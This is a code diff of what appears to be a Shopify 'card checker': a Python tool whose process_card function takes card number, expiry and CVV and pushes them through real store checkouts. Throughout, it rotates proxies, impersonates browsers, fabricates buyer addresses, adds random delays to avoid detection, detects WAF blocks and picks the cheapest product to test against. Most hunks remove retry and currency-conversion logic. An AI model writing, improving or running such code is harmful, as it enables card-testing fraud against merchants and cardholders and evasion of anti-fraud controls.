@@ -139,89 +139,6 @@ def _is_persisted_stale(text):
 # ═══════════════════════════════════════════════════════════════════════
 MIN_PRICE          = 0.20
 SESSION_TIMEOUT    = 25
-
-# ── Storefront GraphQL sortKey "cheapest" fetch config ──
-MIN_VARIANT_PRICE   = 0.20
-SORTKEY_MIN_DELAY   = 0.3
-SORTKEY_MAX_DELAY   = 0.9
-
-
-def _make_ssl_ctx():
-    import ssl
-    ctx = ssl.create_default_context()
-    ctx.check_hostname = False
-    ctx.verify_mode = ssl.CERT_NONE
-    return ctx
-
-
-async def safe_delay():
-    await asyncio.sleep(random.uniform(SORTKEY_MIN_DELAY, SORTKEY_MAX_DELAY))
-
-
-async def fetch_cheapest_via_sortkey(domain, proxy=None, target_variant_id=None):
-    """Fetch the cheapest purchasable variant via the Storefront GraphQL API
-    sorted by price ascending (fast single request). Returns a candidate dict
-    or None."""
-    import aiohttp
-    if not domain.startswith('http'):
-        domain = "https://" + domain
-    q = """
-    query CheapestProducts($first: Int!) {
-        products(first: $first, sortKey: PRICE, reverse: false) {
-            edges { node { handle variants(first: 20) { edges { node {
-                id priceV2 { amount currencyCode } availableForSale requiresShipping
-            }}}}}}}"""
-    headers = {
-        'Content-Type': 'application/json', 'Accept': 'application/json',
-        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
-        'Origin': domain, 'Referer': domain + '/',
-    }
-    data = None
-    try:
-        connector = aiohttp.TCPConnector(ssl=_make_ssl_ctx(), limit=1, limit_per_host=1)
-        timeout = aiohttp.ClientTimeout(total=20)
-        async with aiohttp.ClientSession(connector=connector, timeout=timeout) as session:
-            await safe_delay()
-            async with session.post(
-                f"{domain}/api/2024-01/graphql.json",
-                json={'query': q, 'variables': {'first': 100}},
-                headers=headers, proxy=proxy, timeout=timeout,
-            ) as resp:
-                if resp.status != 200:
-                    return None
-                data = await resp.json()
-    except Exception:
-        return None
-    if not data or data.get('errors'):
-        return None
-    edges = (data.get('data', {}).get('products', {}) or {}).get('edges', []) or []
-    cheapest, cheapest_price, target = None, float('inf'), None
-    for edge in edges:
-        node = edge.get('node', {}) or {}
-        handle = node.get('handle', '')
-        for v in (node.get('variants', {}) or {}).get('edges', []) or []:
-            vn = v.get('node', {}) or {}
-            if not vn.get('availableForSale', True):
-                continue
-            vid = str(vn.get('id', '')).split('/')[-1]
-            try:
-                price = float(vn.get('priceV2', {}).get('amount', '0'))
-            except (ValueError, TypeError):
-                continue
-            entry = {
-                'site': domain, 'price': f"{price:.2f}",
-                'variant_id': vid, 'handle': handle,
-                'link': f"{domain}/products/{handle}",
-                'requires_shipping': bool(vn.get('requiresShipping', True)),
-            }
-            if target_variant_id and vid == str(target_variant_id):
-                target = entry
-                continue
-            if price < MIN_VARIANT_PRICE:
-                continue
-            if price < cheapest_price:
-                cheapest_price, cheapest = price, entry
-    return target if target_variant_id else cheapest
 VAULT_TIMEOUT      = 12
 RECEIPT_POLL_MAX   = 5
 RECEIPT_POLL_DELAY = 1.0
@@ -240,65 +157,6 @@ C2C = {
     "SGD": "SG", "CNY": "CN", "AUD": "AU", "NZD": "NZ", "BRL": "BR",
     "MXN": "MX", "EUR": "DE",
 }
-
-# ── Currency → USD conversion ─────────────────────────────────────────
-# Rates are USD per 1 unit of the listed currency. Fallback rates used if
-# the live fetch fails; live rates are fetched+cached for RATE_TTL seconds.
-_FX_FALLBACK = {
-    "USD": 1.0, "INR": 0.0120, "CAD": 0.73, "GBP": 1.27, "EUR": 1.08,
-    "AUD": 0.66, "NZD": 0.60, "AED": 0.272, "HKD": 0.128, "CHF": 1.12,
-    "THB": 0.028, "JPY": 0.0064, "KRW": 0.00073, "SGD": 0.745, "CNY": 0.138,
-    "BRL": 0.20, "MXN": 0.058, "PLN": 0.25, "CZK": 0.043, "RON": 0.22,
-    "DKK": 0.145, "SEK": 0.095, "NOK": 0.093, "TRY": 0.029, "ZAR": 0.055,
-}
-_FX_CACHE = {"rates": dict(_FX_FALLBACK), "ts": 0.0, "live": False}
-_FX_TTL = 3600.0
-_FX_LOCK = threading.Lock()
-
-
-def _refresh_fx_rates():
-    """Fetch live USD-based rates (open.er-api.com), cache _FX_TTL seconds."""
-    now = time.time()
-    with _FX_LOCK:
-        if now - _FX_CACHE["ts"] < _FX_TTL:
-            return
-    try:
-        import urllib.request
-        req = urllib.request.Request(
-            "https://open.er-api.com/v6/latest/USD",
-            headers={"User-Agent": "Mozilla/5.0"})
-        data = json.loads(urllib.request.urlopen(req, timeout=6).read())
-        rates = data.get("rates") or {}
-        if data.get("result") == "success" and rates.get("INR"):
-            # API returns USD->X; invert to "USD per 1 unit" for our table.
-            inv = {c: (1.0 / r) for c, r in rates.items() if r}
-            inv["USD"] = 1.0
-            with _FX_LOCK:
-                _FX_CACHE["rates"] = {**_FX_FALLBACK, **inv}
-                _FX_CACHE["ts"] = now
-                _FX_CACHE["live"] = True
-    except Exception as e:
-        print(f"[fx] ⚠️ live rate fetch failed: {str(e)[:60]}")
-        with _FX_LOCK:
-            _FX_CACHE["ts"] = now  # back off until next TTL
-
-
-def to_usd(amount, currency):
-    """Convert amount in `currency` to USD. Returns (usd_amount, rate, live)."""
-    try:
-        amt = float(str(amount).replace(",", ""))
-    except (ValueError, TypeError):
-        return 0.0, 1.0, _FX_CACHE["live"]
-    cur = (currency or "USD").upper()
-    if cur == "USD":
-        return round(amt, 2), 1.0, True
-    _refresh_fx_rates()
-    with _FX_LOCK:
-        rate = _FX_CACHE["rates"].get(cur) or _FX_FALLBACK.get(cur)
-        live = _FX_CACHE["live"]
-    if not rate:
-        return round(amt, 2), 1.0, live
-    return round(amt * rate, 2), round(rate, 6), live
 
 SHOPIFY_PAYMENTS_COUNTRIES = {
     "US", "CA", "GB", "IE", "AU", "NZ",
@@ -372,23 +230,23 @@ book = {
 
 BROWSER_PROFILES = [
     {"ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36",
-     "impersonate": "chrome150",
+     "impersonate": "chrome131",
      "sec_ch_ua": '"Brave";v="153", "Not_A Brand";v="8", "Chromium";v="153"',
      "platform": '"Windows"', "mobile": "?0"},
     {"ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36",
-     "impersonate": "chrome150",
+     "impersonate": "chrome131",
      "sec_ch_ua": '"Chromium";v="153", "Not_A Brand";v="8", "Google Chrome";v="153"',
      "platform": '"Windows"', "mobile": "?0"},
     {"ua": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/152.0.0.0 Safari/537.36",
-     "impersonate": "chrome150",
+     "impersonate": "chrome131",
      "sec_ch_ua": '"Chromium";v="152", "Not_A Brand";v="8", "Google Chrome";v="152"',
      "platform": '"macOS"', "mobile": "?0"},
     {"ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
-     "impersonate": "chrome150",
+     "impersonate": "chrome131",
      "sec_ch_ua": '"Chromium";v="131", "Google Chrome";v="131", "Not_A Brand";v="24"',
      "platform": '"Windows"', "mobile": "?0"},
     {"ua": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
-     "impersonate": "chrome150",
+     "impersonate": "chrome131",
      "sec_ch_ua": '"Chromium";v="131", "Google Chrome";v="131", "Not_A Brand";v="24"',
      "platform": '"Linux"', "mobile": "?0"},
 ]
@@ -832,14 +690,6 @@ def _cc_bin(cc):
     return digits[:8] if len(digits) >= 8 else None
 
 
-def _safe_poll_seconds(val, default=2.0):
-    try:
-        f = float(val)
-        return f if f > 0 else default
-    except (TypeError, ValueError):
-        return default
-
-
 def _gen_attempt_token(source_id):
     alphabet = string.ascii_lowercase + string.digits
     return f"{source_id}-{''.join(secrets.choice(alphabet) for _ in range(11))}"
@@ -1037,14 +887,6 @@ def pick_addr(currency):
         e = _gen_us_addr()
         print(f"[address] 🎯 picked US (currency={currency})")
         return e
-    # Currency has an address book but its country isn't a Shopify-Payments
-    # country (e.g. INR -> IN). Still MATCH the presentment currency by using
-    # the geo-correct address; otherwise the buyer identity mismatches.
-    if cc and cc in book:
-        e = random.choice(book[cc]).copy()
-        e["countryCode"] = cc
-        print(f"[address] 🎯 picked {cc} (currency={currency}, non-gateway)")
-        return e
     for cur, c in C2C.items():
         if cur == currency and c in book and c in SHOPIFY_PAYMENTS_COUNTRIES:
             e = random.choice(book[c]).copy()
@@ -1124,16 +966,20 @@ async def detect_currency_via_cartjs(session, domain, proxy, profile):
 
 
 async def detect_store_currency(session, domain, proxy, profile):
-    # meta.json reports the shop's PRIMARY currency; cart.js reflects the
-    # buyer's GEO session and can disagree (e.g. meta=USD / cart=INR from
-    # a datacenter IP). Prefer meta.json, fall back to cart.js.
-    for detector in (detect_currency_via_meta, detect_currency_via_cartjs):
-        try:
-            r = await detector(session, domain, proxy, profile)
-            if isinstance(r, str) and r:
-                return r
-        except Exception:
-            continue
+    tasks = [
+        asyncio.create_task(detect_currency_via_cartjs(session, domain, proxy, profile)),
+        asyncio.create_task(detect_currency_via_meta(session, domain, proxy, profile)),
+    ]
+    try:
+        for coro in asyncio.as_completed(tasks):
+            try:
+                r = await coro
+                if isinstance(r, str) and r:
+                    for t in tasks:
+                        if not t.done(): t.cancel()
+                    return r
+            except Exception: continue
+    except Exception: pass
     return "USD"
 
 
@@ -1214,21 +1060,13 @@ async def storefront_cart_add(session, domain, numeric_variant_id, quantity,
     h["accept"] = "application/json, text/javascript, */*; q=0.01"
     h["x-requested-with"] = "XMLHttpRequest"
     h["referer"] = referer or f"{domain}/"
-    r = None
-    _last_err = None
-    for _ctry in range(3):
-        try:
-            r = await session.post(f"{domain}/cart/add.js",
-                                   data={"id": str(numeric_variant_id), "quantity": str(quantity),
-                                         "form_type": "product", "utf8": "✓"},
-                                   headers=h, proxy=proxy, timeout=15)
-            break
-        except Exception as e:
-            _last_err = e
-            print(f"[cart] ❌ try{_ctry+1} {str(e)[:120]}")
-            if _ctry < 2:
-                await asyncio.sleep(0.5 + _ctry * 0.5)
-    if r is None:
+    try:
+        r = await session.post(f"{domain}/cart/add.js",
+                               data={"id": str(numeric_variant_id), "quantity": str(quantity),
+                                     "form_type": "product", "utf8": "✓"},
+                               headers=h, proxy=proxy, timeout=15)
+    except Exception as e:
+        print(f"[cart] ❌ {str(e)[:150]}")
         return False, "Change Proxy"
     if r.status_code == 422:
         try:
@@ -1473,7 +1311,7 @@ def _extract_amounts_from_seller(sp):
         "checkout_total": None, "total": None, "running": None,
         "payment_identifier": None, "payment_stable_id": None,
         "payment_due_at": None, "payment_special": None,
-        "gateway": None, "flexibility_terms": None,
+        "gateway": None,
     }
     try:
         v = (sp.get("checkoutTotal") or {}).get("value", {}).get("amount")
@@ -1502,9 +1340,6 @@ def _extract_amounts_from_seller(sp):
             out["payment_stable_id"] = pl[0].get("stableId")
             out["payment_due_at"] = pl[0].get("dueAt")
             out["payment_special"] = pl[0].get("specialInstructions")
-        pft = pay.get("paymentFlexibilityPaymentTermsTemplate")
-        if isinstance(pft, dict) and pft.get("id"):
-            out["flexibility_terms"] = pft
     except Exception: pass
     return out
 
@@ -1544,42 +1379,20 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                 warm_headers = build_headers(profile, ourl, for_document=True)
                 xhr_headers = build_headers(profile, ourl, for_document=False)
 
-            # Warmup. A DEAD proxy (connect refused / cannot connect /
-            # resolve / timeout) must fail FAST — retrying a dead proxy
-            # wastes ~45s per card. Only retry on transient blips. On any
-            # hard connection error we return "Change Proxy" immediately
-            # so /sh shows it instead of hanging.
-            _warm_ok = False
-            _dead_proxy = False
-            _HARD_FAIL = ("could not connect", "connection refused",
-                          "failed to connect", "could not resolve",
-                          "resolver", "connect timeout", "timed out",
-                          "operation timed out", "connection reset",
-                          "proxy connect", "cannot connect", "ssl",
-                          "err_proxy")
-            for _wtry in range(2):
-                try:
-                    await session.get(ourl, headers=warm_headers, proxy=proxy,
-                                      timeout=8, allow_redirects=True)
-                    print(f"[warmup] ✅ {time.time()-t0:.2f}s root primed")
-                    _warm_ok = True
-                    break
-                except Exception as e:
-                    _elow = str(e).lower()
-                    print(f"[warmup] ⚠️ try{_wtry+1} {_elow[:80]}")
-                    if any(k in _elow for k in _HARD_FAIL):
-                        _dead_proxy = True
-                        break
-                    if _wtry < 1:
-                        await asyncio.sleep(0.5)
-            if not _warm_ok:
-                print(f"[warmup] ❌ proxy dead/unreachable — fail fast")
+            try:
+                await session.get(ourl, headers=warm_headers, proxy=proxy,
+                                  timeout=8, allow_redirects=True)
+                print(f"[warmup] ✅ {time.time()-t0:.2f}s root primed")
+            except Exception as e:
+                print(f"[warmup] ⚠️ {str(e)[:80]}")
                 return False, "Change Proxy", gateway, variant_price_fallback, currency
 
-            # No NOT_SHOPIFY validation — proceed straight into the Shopify
-            # checkout payload flow for every site (non-Shopify simply fails
-            # naturally downstream).
-            print(f"[verify] ➜ payload flow (no Shopify pre-check)")
+            # 🔥 FIX: Abort if this isn't a Shopify site
+            is_shopify = await verify_shopify_store(session, ourl, proxy, profile)
+            if not is_shopify:
+                print(f"[verify] ❌ Not a Shopify store (meta.json/cart.js failed)")
+                return False, "NOT_SHOPIFY", gateway, variant_price_fallback, currency
+            print(f"[verify] ✅ Confirmed Shopify store")
 
             if variant_id:
                 res = await asyncio.gather(detect_store_currency(session, ourl, proxy, profile),
@@ -1588,25 +1401,12 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                 candidate = None
                 print(f"[detect] ✅ {time.time()-t0:.2f}s currency={currency} candidate=provided")
             else:
-                # Currency detect + cheapest fetch. Prefer the fast Storefront
-                # GraphQL sortKey approach; fall back to products.json scan.
                 res = await asyncio.gather(
                     detect_store_currency(session, ourl, proxy, profile),
+                    fetch_cheapest_candidate(session, ourl, profile, proxy),
                     return_exceptions=True)
                 if isinstance(res[0], str) and res[0]: currency = res[0]
-                candidate = None
-                try:
-                    candidate = await fetch_cheapest_via_sortkey(ourl, proxy=proxy)
-                    if candidate:
-                        print(f"[detect] ✅ sortkey cheapest {candidate['variant_id']} @ {candidate['price']}")
-                except Exception as _ske:
-                    print(f"[detect] sortkey failed: {str(_ske)[:80]}")
-                if not candidate:
-                    try:
-                        _c = await fetch_cheapest_candidate(session, ourl, profile, proxy)
-                        candidate = _c if not isinstance(_c, Exception) else None
-                    except Exception:
-                        candidate = None
+                candidate = res[1] if not isinstance(res[1], Exception) else None
                 print(f"[detect] ✅ {time.time()-t0:.2f}s currency={currency} candidate={'yes' if candidate else 'no'}")
 
             if not candidate and not variant_id:
@@ -1640,19 +1440,6 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
 
             checkout_url, text, response = await resolve_checkout_after_cart(
                 session, ourl, cart_html, proxy, profile)
-            # Checkout page can be WAF-challenged transiently on datacenter
-            # proxies — retry the resolve up to 2 more times before declaring
-            # Change Proxy (real block).
-            _crtry = 0
-            while (not checkout_url or not response or is_waf_block(text or "")) and _crtry < 2:
-                _crtry += 1
-                print(f"[checkout] ♻️ WAF/empty — re-resolving ({_crtry}/2)")
-                await asyncio.sleep(1.0 + _crtry)
-                try:
-                    checkout_url, text, response = await resolve_checkout_after_cart(
-                        session, ourl, cart_html, proxy, profile)
-                except Exception as _ce:
-                    print(f"[checkout] re-resolve exc {str(_ce)[:80]}")
             if not checkout_url or not response:
                 if is_waf_block(text or ""):
                     return False, "Change Proxy", gateway, variant_price_fallback, currency
@@ -1802,10 +1589,8 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                         print(f"[currency] 🔧 {currency} → {html_currency} (from checkout HTML)")
                         currency = html_currency
 
-            # Address country must follow the FINAL presentment currency
-            # (the checkout HTML is authoritative; cart.js can be a stale
-            # geo-session artifact like INR-vs-USD). Mismatch here triggers
-            # BUYER_IDENTITY_PRESENTMENT_CURRENCY_DOES_NOT_MATCH.
+            unesc = text.replace("&quot;", '"').replace("&amp;", "&").replace("&#39;", "'")
+            
             addr = pick_addr(currency)
             country_code = addr["countryCode"]
 
@@ -1887,7 +1672,6 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
             delivery_strategy = ""
             no_delivery_mode = not cart_requires_shipping
             checkpoint_data = None
-            _invalid_var_retried = False
 
             # 🔥 FIX: delivery address needs to be a partialStreetAddress, not "any"
             initial_delivery = {
@@ -1904,7 +1688,7 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                         "options": {}
                     },
                     "targetMerchandiseLines": {"any": True},
-                    "deliveryMethodTypes": ["NONE"] if no_delivery_mode else ["SHIPPING"],
+                    "deliveryMethodTypes": ["SHIPPING"],
                     "expectedTotalPrice": {"any": True}, 
                     "destinationChanged": True
                 }],
@@ -1913,10 +1697,6 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                 "prefetchShippingRatesStrategy": None, 
                 "supportsSplitShipping": True,
             }
-            if no_delivery_mode:
-                # Digital-only cart: a NONE delivery line must not carry a
-                # shipping address or a SHIPPING strategy.
-                initial_delivery["deliveryLines"] = [_delivery_none_line(None)]
 
             # ── Proposal variables
             # 🔥 FIX: For P1, do not send stableId, let Shopify figure it out.
@@ -2008,65 +1788,19 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
             if rtype == "CheckpointDenied":
                 return False, "Checkpoint Denied", gateway, variant_price_fallback, currency
             if rtype == "Throttled":
-                wait = _safe_poll_seconds(result.get("pollAfter"))
+                wait = float(result.get("pollAfter") or 2.0)
                 await asyncio.sleep(max(wait, 1.5))
                 return False, "Throttled", gateway, variant_price_fallback, currency
             if rtype == "NegotiationResultFailed":
                 print(f"\n[P1] ❌ NegotiationResultFailed — FULL RESPONSE:")
                 print(json.dumps(resp_json, indent=2)[:1500]) # Print first 1500 chars
-
+                
                 errors = result.get("errors") or []
                 for err in errors:
                     print(f"[P1] ⚠️ Error Code: {err.get('code')} | Message: {err.get('localizedMessage')}")
-
+                
                 real_err = extract_real_error_from_text(resp_text)
-
-                # 🔥 FIX: cold checkout sessions can reject the first proposal with
-                # INVALID_VARIABLE (an unmapped/unsynced negotiation field on the raw
-                # cold session). It is a store/session quirk, NOT a card verdict. Retry
-                # the proposal once in-session so we surface the real auth result.
-                _err_upper = (str(real_err) or "").upper()
-                if "INVALID_VARIABLE" in _err_upper and not _invalid_var_retried:
-                    _invalid_var_retried = True
-                    print("[P1] 🔁 INVALID_VARIABLE cold-session — retrying proposal in-session")
-                    await asyncio.sleep(0.8)
-                    # Drop any half-populated negotiation state so the retry is clean
-                    proposal_variables.pop("checkpointData", None)
-                    proposal_variables["queueToken"] = queueToken or ""
-                    response, resp_text = await gql(
-                        session, "Proposal", headers, proposal_payload, proxy,
-                        checkout_html=text, checkout_origin=checkout_origin,
-                        build_id=build_id, profile=profile)
-                    if resp_text == "Change Proxy":
-                        return False, "Change Proxy", gateway, variant_price_fallback, currency
-                    if is_waf_block(resp_text):
-                        return False, "Change Proxy (WAF on P1-retry)", gateway, variant_price_fallback, currency
-                    try:
-                        resp_json = json.loads(resp_text)
-                    except json.JSONDecodeError:
-                        return False, "Bad proposal#1 response", gateway, variant_price_fallback, currency
-                    if "errors" in resp_json:
-                        return False, f"GraphQL Error: {resp_json['errors'][0].get('message', 'unknown')}", \
-                               gateway, variant_price_fallback, currency
-                    result = (resp_json.get("data", {}).get("session", {})
-                              .get("negotiate", {}).get("result", {})) or {}
-                    rtype = result.get("__typename", "")
-                    if rtype == "NegotiationResultFailed":
-                        real_err = extract_real_error_from_text(resp_text)
-                        return False, real_err or "NEGOTIATION_FAILED", gateway, variant_price_fallback, currency
-                    checkpoint_data = result.get("checkpointData")
-                    if result.get("queueToken"):
-                        queueToken = result["queueToken"]
-                        headers["x-checkout-queue-token"] = queueToken
-                        proposal_variables["queueToken"] = queueToken
-                    if checkpoint_data:
-                        proposal_variables["checkpointData"] = checkpoint_data
-                    seller = result.get("sellerProposal") or {}
-                    _d = seller.get("delivery") or {}
-                    dtype = _d.get("__typename", "")
-                    print(f"[P1-retry] ✅ dtype={dtype!r}")
-                else:
-                    return False, real_err or "NEGOTIATION_FAILED", gateway, variant_price_fallback, currency
+                return False, real_err or "NEGOTIATION_FAILED", gateway, variant_price_fallback, currency
 
             checkpoint_data = result.get("checkpointData")
             if result.get("queueToken"):
@@ -2156,65 +1890,6 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                     if _sid: negotiated_stable_id = _sid
                 except Exception:
                     pass
-
-            # 🔥 FIX: If Shopify reports delivery Unavailable but the item is
-            # marked shipping-required, retry the proposal asking for a NONE
-            # delivery method. Some "digital/physical mix" stores only resolve
-            # a total under a digital-style line; blindly waiting yields
-            # TOTAL_NOT_RESOLVED / DELIVERY_UNAVAILABLE forever.
-            if dtype == "UnavailableTerms" and not no_delivery_mode:
-                try:
-                    _none_payload = {
-                        "variables": {
-                            **proposal_variables,
-                            "delivery": {
-                                "deliveryLines": [_delivery_none_line(negotiated_stable_id)],
-                                "noDeliveryRequired": [],
-                                "useProgressiveRates": True,
-                                "prefetchShippingRatesStrategy": None,
-                                "interfaceFlow": "SHOPIFY",
-                                "supportsSplitShipping": True,
-                            },
-                        },
-                        "operationName": "Proposal",
-                    }
-                    _r_none, _nresp_text = await gql(
-                        session, "Proposal", headers, _none_payload, proxy,
-                        checkout_html=text, checkout_origin=checkout_origin,
-                        build_id=build_id, profile=profile)
-                    _nt = _nresp_text
-                    if not _nt or _nt == "Change Proxy":
-                        raise ValueError("none-retry no body")
-                    _nj = json.loads(_nt)
-                    _nr = (_nj.get("data", {}).get("session", {})
-                           .get("negotiate", {}).get("result", {})) or {}
-                    _ns = _nr.get("sellerProposal") or {}
-                    _nd = _ns.get("delivery") or {}
-                    _ndt = _nd.get("__typename", "")
-                    _nct = (_positive_amount((_ns.get("checkoutTotal") or {}).get("value", {}).get("amount"))
-                            or _positive_amount((_ns.get("total") or {}).get("value", {}).get("amount")))
-                    print(f"[P1-none] dtype={_ndt!r} total={_nct!r}")
-                    if _ndt == "FilledDeliveryTerms" or _nct:
-                        no_delivery_mode = True
-                        if _nr.get("queueToken"):
-                            queueToken = _nr["queueToken"]
-                            headers["x-checkout-queue-token"] = queueToken
-                            proposal_variables["queueToken"] = queueToken
-                        if _nr.get("checkpointData"):
-                            checkpoint_data = _nr["checkpointData"]
-                            proposal_variables["checkpointData"] = checkpoint_data
-                        _namt = _extract_amounts_from_seller(_ns)
-                        if _namt["checkout_total"]: checkout_total = _namt["checkout_total"]
-                        if _namt["total"]: total_amount = _namt["total"]
-                        if _namt["payment_identifier"]: payment_identifier = _namt["payment_identifier"]
-                        if _namt["gateway"]: gateway = _namt["gateway"]
-                        if _namt["payment_stable_id"]: payment_stable_id = _namt["payment_stable_id"]
-                        if _namt["payment_due_at"] is not None: payment_due_at = _namt["payment_due_at"]
-                        if _namt["payment_special"]: payment_special = _namt["payment_special"]
-                        if _namt["flexibility_terms"]: flexibility_terms = _namt["flexibility_terms"]
-                        delivery_unavailable = False
-                except Exception as _e_none:
-                    print(f"[P1-none] skip: {str(_e_none)[:80]}")
 
             if no_delivery_mode:
                 active_delivery_input = {
@@ -2308,8 +1983,6 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
             payment_stable_id = amt["payment_stable_id"]
             payment_due_at = amt["payment_due_at"]
             payment_special = amt["payment_special"]
-            flexibility_terms = amt["flexibility_terms"]
-            delivery_unavailable = ((_s2.get("delivery") or {}).get("__typename") == "UnavailableTerms")
 
             print(f"[amount] P2: checkout={checkout_total!r} total={total_amount!r}")
 
@@ -2349,8 +2022,6 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                         if amt["payment_stable_id"]: payment_stable_id = amt["payment_stable_id"]
                         if amt["payment_due_at"]: payment_due_at = amt["payment_due_at"]
                         if amt["payment_special"]: payment_special = amt["payment_special"]
-                        if amt["flexibility_terms"]: flexibility_terms = amt["flexibility_terms"]
-                        delivery_unavailable = ((_s_tp.get("delivery") or {}).get("__typename") == "UnavailableTerms")
                         if _positive_amount(checkout_total) or _positive_amount(total_amount):
                             break
                     except Exception as e:
@@ -2359,12 +2030,6 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
 
             final_total = (_positive_amount(checkout_total) or _positive_amount(total_amount))
             if final_total is None:
-                # Total stayed an AnyConstraint => Shopify never resolved
-                # delivery terms (usually `UnavailableTerms` because the
-                # shipping address/market can't ship this item). Surface
-                # that instead of a blind TOTAL_NOT_RESOLVED.
-                if delivery_unavailable:
-                    return False, "DELIVERY_UNAVAILABLE", gateway, variant_price_fallback, currency
                 return False, "TOTAL_NOT_RESOLVED", gateway, variant_price_fallback, currency
             try: final_total = f"{float(final_total):.2f}"
             except (ValueError, TypeError): pass
@@ -2481,7 +2146,6 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                 if amt3["payment_stable_id"]: payment_stable_id = amt3["payment_stable_id"]
                 if amt3["payment_due_at"] is not None: payment_due_at = amt3["payment_due_at"]
                 if amt3["payment_special"]: payment_special = amt3["payment_special"]
-                if amt3["flexibility_terms"]: flexibility_terms = amt3["flexibility_terms"]
                 new_total = (_positive_amount(amt3["checkout_total"])
                              or _positive_amount(amt3["total"]))
                 if new_total:
@@ -2700,7 +2364,7 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
             elif result_type == "TooManyRequests":
                 return False, "TOO_MANY_REQUESTS", gateway, final_total, currency
             elif result_type == "Throttled":
-                wait = _safe_poll_seconds(submit_data.get("pollAfter"))
+                wait = float(submit_data.get("pollAfter") or 2.0)
                 await asyncio.sleep(max(wait, 1.5))
                 return False, "Throttled", gateway, final_total, currency
             elif result_type == "CheckpointDenied":
@@ -2881,11 +2545,9 @@ def shopify_checker():
             print(f"[REQ] ❌ RAW: {str(message)[:400]}")
         try: pf = float(str(price).replace(",", ""))
         except (ValueError, TypeError): pf = 0.0
-        price_usd, fx_rate, fx_live = to_usd(pf, currency)
-        print(f"[REQ] 🏁 {elapsed:.2f}s | {clean} | {pf} {currency} (~${price_usd} USD) | status={success}")
+        print(f"[REQ] 🏁 {elapsed:.2f}s | {clean} | {pf} {currency} | status={success}")
         return _pretty({
             "Gateway": gateway, "Price": pf, "Currency": currency,
-            "PriceUSD": price_usd, "FXRate": fx_rate, "FXLive": fx_live,
             "Response": clean, "Status": success,
             "cc": cc_string, "Time": f"{elapsed:.2f}s",
         })
